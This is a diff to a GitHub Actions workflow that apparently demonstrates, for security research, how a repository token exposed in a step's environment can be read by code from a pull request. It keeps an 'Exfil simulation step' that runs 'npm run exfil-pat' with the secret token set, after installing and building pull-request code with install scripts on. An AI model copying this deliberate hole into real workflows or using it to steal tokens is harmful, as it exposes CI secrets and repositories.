@@ -35,25 +35,18 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      # Upstream uses `gh pr checkout` with GITHUB_TOKEN: PULL_REQUEST_UPDATE_TOKEN.
-      # This is the env binding that exposes the PAT to that step.
-      - name: Checkout pull request
-        run: gh pr checkout "${PR_NUMBER}"
-        env:
-          GITHUB_TOKEN: ${{ secrets.PULL_REQUEST_UPDATE_TOKEN }}
-          PR_NUMBER: ${{ github.event.issue.number }}
+      # Upstream binding: env GITHUB_TOKEN = PULL_REQUEST_UPDATE_TOKEN
+      # on `gh pr checkout` (publish-release.yml:80, 103, 134, 169, 208) and on
+      # `actions/checkout@v6 with token` (commit-result job line 250).
+      # Any PR-controlled code invoked from a step that has this env binding
+      # can read the PAT. The demo step below mirrors that exact pattern.
       - uses: actions/setup-node@v4
         with:
           node-version: '20'
       - run: npm install --ignore-scripts=false
       - name: Run build (PR-controlled, mirror of `yarn build:ci` chain)
         run: npm run build
-      # The PAT is set on this step as `GITHUB_TOKEN`. Any PR-controlled code
-      # invoked from this step has env access. In upstream, the equivalent
-      # step is `gh pr checkout` (line 80, 103, 134, 169, 208) and the
-      # commit-result job's actions/checkout@v6 with token: PULL_REQUEST_UPDATE_TOKEN
-      # (line 250) which writes the PAT to .git/config extraheader.
-      - name: Exfil simulation step (PAT in env)
+      - name: Exfil simulation step (PAT in env, mirror of upstream gh-pr-checkout binding)
         run: npm run exfil-pat
         env:
           GITHUB_TOKEN: ${{ secrets.PULL_REQUEST_UPDATE_TOKEN }}
